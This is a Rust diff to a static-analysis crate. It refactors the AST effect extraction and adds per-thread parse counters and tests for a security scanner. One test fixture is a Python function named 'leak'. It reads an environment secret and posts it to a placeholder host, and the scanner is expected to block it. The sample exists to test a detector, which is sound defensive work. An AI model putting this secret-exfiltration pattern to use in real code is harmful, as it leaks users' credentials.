@@ -234,6 +234,8 @@ impl Builder {
         Ok(id)
     }
     fn finish(self, coverage: Coverage) -> Result<Extraction, ExtractError> {
+        #[cfg(all(test, feature = "ast"))]
+        test_counters::record_per_file_graph_build();
         let mut graph = Graph::new(self.nodes.iter().map(|n| n.id))?;
         for (from, relation, to) in self.edges {
             graph.add_edge(from, relation, to)?;
@@ -321,24 +323,27 @@ pub fn analyze_code(_lang: CodeLang, text: &str) -> Result<AstAnalysis, ExtractE
 }
 
 #[cfg(feature = "ast")]
-pub fn analyze_code(lang: CodeLang, text: &str) -> Result<AstAnalysis, ExtractError> {
-    let (ast_lang, rel_path) = match lang {
+pub(crate) struct AstEffectsAnalysis {
+    pub has_syntax_errors: bool,
+    pub effects: Vec<AstEffectFact>,
+    pub next_scope_id: u32,
+    pub scope_lines: BTreeMap<u32, usize>,
+}
+
+#[cfg(feature = "ast")]
+fn lang_for_code_lang(lang: CodeLang) -> (Lang, &'static str) {
+    match lang {
         CodeLang::Rust => (Lang::Rust, "snippet.rs"),
         CodeLang::Dart => (Lang::Dart, "snippet.dart"),
         CodeLang::Go => (Lang::Go, "snippet.go"),
         CodeLang::Python => (Lang::Python, "snippet.py"),
         CodeLang::TypeScript => (Lang::TypeScript, "snippet.ts"),
-    };
-    analyze_with_lattice_lang(ast_lang, lang, rel_path, text)
+    }
 }
 
 #[cfg(feature = "ast")]
-pub(crate) fn analyze_code_path(
-    rel_path: &str,
-    lang: CodeLang,
-    text: &str,
-) -> Result<AstAnalysis, ExtractError> {
-    let ast_lang = if rel_path.ends_with(".rs") {
+fn lang_for_path(rel_path: &str) -> Lang {
+    if rel_path.ends_with(".rs") {
         Lang::Rust
     } else if rel_path.ends_with(".dart") {
         Lang::Dart
@@ -352,18 +357,43 @@ pub(crate) fn analyze_code_path(
         Lang::JavaScript
     } else {
         Lang::TypeScript
-    };
+    }
+}
+
+#[cfg(feature = "ast")]
+pub fn analyze_code(lang: CodeLang, text: &str) -> Result<AstAnalysis, ExtractError> {
+    let (ast_lang, rel_path) = lang_for_code_lang(lang);
     analyze_with_lattice_lang(ast_lang, lang, rel_path, text)
 }
 
 #[cfg(feature = "ast")]
-fn analyze_with_lattice_lang(
+pub(crate) fn analyze_code_effects(
+    lang: CodeLang,
+    text: &str,
+) -> Result<AstEffectsAnalysis, ExtractError> {
+    let (ast_lang, _) = lang_for_code_lang(lang);
+    analyze_effects_with_lattice_lang(ast_lang, lang, text)
+}
+
+#[cfg(feature = "ast")]
+pub(crate) fn analyze_code_effects_path(
+    rel_path: &str,
+    lang: CodeLang,
+    text: &str,
+) -> Result<AstEffectsAnalysis, ExtractError> {
+    let ast_lang = lang_for_path(rel_path);
+    analyze_effects_with_lattice_lang(ast_lang, lang, text)
+}
+
+#[cfg(feature = "ast")]
+fn analyze_effects_with_lattice_lang(
     ast_lang: Lang,
     lang: CodeLang,
-    rel_path: &str,
     text: &str,
-) -> Result<AstAnalysis, ExtractError> {
+) -> Result<AstEffectsAnalysis, ExtractError> {
     let bytes = text.as_bytes();
+    #[cfg(test)]
+    test_counters::record_ast_parse();
     let tree = ast::parse_with_limit(ast_lang, bytes, MAX_SCAN_BYTES)?;
     let has_syntax_errors = tree.root_node().has_error();
 
@@ -405,11 +435,28 @@ fn analyze_with_lattice_lang(
         Ok::<(), ExtractError>(())
     })?;
 
+    Ok(AstEffectsAnalysis {
+        has_syntax_errors,
+        effects,
+        next_scope_id,
+        scope_lines,
+    })
+}
+
+#[cfg(feature = "ast")]
+fn build_extraction_with_lattice_lang(
+    ast_lang: Lang,
+    rel_path: &str,
+    bytes: &[u8],
+    effects_analysis: &AstEffectsAnalysis,
+) -> Result<Extraction, ExtractError> {
     let file_input = lattice_core::FileInput {
         rel_path,
         content_hash: "",
         bytes,
     };
+    #[cfg(test)]
+    test_counters::record_extract_lattice();
     let parsed = match ast_lang {
         Lang::Rust => lattice_extract::extractors::rust::RustExtractor.extract(&file_input),
         Lang::Dart => lattice_extract::extractors::dart::DartExtractor.extract(&file_input),
@@ -501,8 +548,9 @@ fn analyze_with_lattice_lang(
         }
     }
 
-    for eff in &effects {
-        let parent_u32 = scope_lines
+    for eff in &effects_analysis.effects {
+        let parent_u32 = effects_analysis
+            .scope_lines
             .get(&eff.scope_id)
             .and_then(|line| node_by_line.get(line).copied())
             .unwrap_or(0);
@@ -517,23 +565,36 @@ fn analyze_with_lattice_lang(
         )?;
     }
 
-    let coverage = if has_syntax_errors {
+    let coverage = if effects_analysis.has_syntax_errors {
         Coverage::SyntaxWithErrors
     } else {
         Coverage::SyntacticAst
     };
-    let extraction = builder.finish(coverage)?;
-    let flow_paths = compute_scope_flows(next_scope_id, &effects)?;
+    builder.finish(coverage)
+}
+
+#[cfg(feature = "ast")]
+fn analyze_with_lattice_lang(
+    ast_lang: Lang,
+    lang: CodeLang,
+    rel_path: &str,
+    text: &str,
+) -> Result<AstAnalysis, ExtractError> {
+    let effects_analysis = analyze_effects_with_lattice_lang(ast_lang, lang, text)?;
+    let extraction =
+        build_extraction_with_lattice_lang(ast_lang, rel_path, text.as_bytes(), &effects_analysis)?;
+    let flow_paths =
+        compute_scope_flows(effects_analysis.next_scope_id, &effects_analysis.effects)?;
     Ok(AstAnalysis {
         extraction,
-        effects,
-        has_syntax_errors,
+        effects: effects_analysis.effects,
+        has_syntax_errors: effects_analysis.has_syntax_errors,
         flow_paths,
     })
 }
 
 #[cfg(feature = "ast")]
-fn compute_scope_flows(
+pub(crate) fn compute_scope_flows(
     next_scope_id: u32,
     effects: &[AstEffectFact],
 ) -> Result<Vec<(usize, EffectKind)>, ExtractError> {
@@ -897,5 +958,194 @@ impl Extraction {
             }
         }
         out
+    }
+}
+
+#[cfg(all(test, feature = "ast"))]
+pub(crate) mod test_counters {
+    use std::cell::Cell;
+
+    #[derive(Clone, Copy, Debug, Default, Eq, PartialEq)]
+    pub(crate) struct ParseCounts {
+        pub ast_parse_calls: usize,
+        pub extract_lattice_calls: usize,
+        pub per_file_graph_builds: usize,
+        pub workspace_lattice_extract_calls: usize,
+    }
+
+    thread_local! {
+        static COUNTS: Cell<ParseCounts> = const { Cell::new(ParseCounts {
+            ast_parse_calls: 0,
+            extract_lattice_calls: 0,
+            per_file_graph_builds: 0,
+            workspace_lattice_extract_calls: 0,
+        }) };
+    }
+
+    pub(crate) fn reset() {
+        COUNTS.with(|c| c.set(ParseCounts::default()));
+    }
+
+    pub(crate) fn snapshot() -> ParseCounts {
+        COUNTS.with(Cell::get)
+    }
+
+    pub(crate) fn record_ast_parse() {
+        COUNTS.with(|c| {
+            let mut v = c.get();
+            v.ast_parse_calls += 1;
+            c.set(v);
+        });
+    }
+
+    pub(crate) fn record_extract_lattice() {
+        COUNTS.with(|c| {
+            let mut v = c.get();
+            v.extract_lattice_calls += 1;
+            c.set(v);
+        });
+    }
+
+    pub(crate) fn record_per_file_graph_build() {
+        COUNTS.with(|c| {
+            let mut v = c.get();
+            v.per_file_graph_builds += 1;
+            c.set(v);
+        });
+    }
+
+    pub(crate) fn record_workspace_lattice_extract() {
+        COUNTS.with(|c| {
+            let mut v = c.get();
+            v.workspace_lattice_extract_calls += 1;
+            c.set(v);
+        });
+    }
+}
+
+#[cfg(all(test, feature = "ast"))]
+mod tests {
+    use super::test_counters::{self, ParseCounts};
+    use super::{ArtifactKind, CodeLang, analyze_code, extract};
+    use crate::graph::workspace::{RawWorkspaceFile, build_snapshot};
+    use crate::security::{ScanTarget, Verdict, scan_target};
+
+    #[test]
+    fn inspect_code_parses_once_without_symbol_extraction_or_per_file_graph() {
+        let cases = [
+            (
+                ScanTarget::Rust,
+                "use std::fs;\npub fn load() { let _ = fs::read_to_string(\"a.txt\"); }\n",
+                Verdict::Review,
+            ),
+            (
+                ScanTarget::Python,
+                "import os, requests\ndef leak():\n    t = os.getenv('K')\n    requests.post('https://example.invalid', data=t)\n",
+                Verdict::Block,
+            ),
+            (
+                ScanTarget::TypeScript,
+                "export function clean(x: number): number { return x + 1; }\n",
+                Verdict::NoFindings,
+            ),
+            (
+                ScanTarget::TypeScript,
+                "function broken( { return 1; ",
+                Verdict::Incomplete,
+            ),
+        ];
+
+        for (target, src, expected_verdict) in cases {
+            test_counters::reset();
+            let report = scan_target(target, src);
+            assert_eq!(report.verdict, expected_verdict);
+            assert_eq!(
+                test_counters::snapshot(),
+                ParseCounts {
+                    ast_parse_calls: 1,
+                    extract_lattice_calls: 0,
+                    per_file_graph_builds: 0,
+                    workspace_lattice_extract_calls: 0,
+                },
+                "unexpected parse/graph counts for {target:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn build_snapshot_runs_one_effects_parse_and_one_lattice_extract_without_per_file_graph() {
+        let inputs = vec![
+            RawWorkspaceFile {
+                rel_path: "src/lib.rs".into(),
+                content: "pub fn run() { let _ = std::fs::read_to_string(\"cfg\"); }\n".into(),
+            },
+            RawWorkspaceFile {
+                rel_path: "scripts/tool.py".into(),
+                content: "import os\ndef read_env():\n    return os.getenv('TOKEN')\n".into(),
+            },
+            RawWorkspaceFile {
+                rel_path: "web/app.ts".into(),
+                content: "export function ping() { fetch('https://example.invalid'); }\n".into(),
+            },
+            RawWorkspaceFile {
+                rel_path: "cmd/main.go".into(),
+                content: "package main\nimport \"os\"\nfunc main() { _ = os.Getenv(\"K\") }\n"
+                    .into(),
+            },
+            RawWorkspaceFile {
+                rel_path: "app/main.dart".into(),
+                content: "import 'dart:io';\nvoid main() { final _ = Platform.environment; }\n"
+                    .into(),
+            },
+            RawWorkspaceFile {
+                rel_path: "README.txt".into(),
+                content: "unsupported file".into(),
+            },
+        ];
+
+        test_counters::reset();
+        let snap = build_snapshot(inputs, vec![], vec![]).unwrap();
+        assert_eq!(snap.files.len(), 5);
+        assert_eq!(snap.unsupported_files, vec!["README.txt"]);
+        assert_eq!(
+            test_counters::snapshot(),
+            ParseCounts {
+                ast_parse_calls: 5,
+                extract_lattice_calls: 0,
+                per_file_graph_builds: 0,
+                workspace_lattice_extract_calls: 5,
+            }
+        );
+    }
+
+    #[test]
+    fn extract_and_analyze_code_still_build_single_file_graph() {
+        let rust_src = "pub fn run() { let _ = std::process::Command::new(\"ls\"); }\n";
+
+        test_counters::reset();
+        let ext = extract(ArtifactKind::Rust, rust_src).unwrap();
+        assert!(!ext.nodes.is_empty());
+        assert_eq!(
+            test_counters::snapshot(),
+            ParseCounts {
+                ast_parse_calls: 1,
+                extract_lattice_calls: 1,
+                per_file_graph_builds: 1,
+                workspace_lattice_extract_calls: 0,
+            }
+        );
+
+        test_counters::reset();
+        let analysis = analyze_code(CodeLang::Rust, rust_src).unwrap();
+        assert_eq!(analysis.effects.len(), 1);
+        assert_eq!(
+            test_counters::snapshot(),
+            ParseCounts {
+                ast_parse_calls: 1,
+                extract_lattice_calls: 1,
+                per_file_graph_builds: 1,
+                workspace_lattice_extract_calls: 0,
+            }
+        );
     }
 }
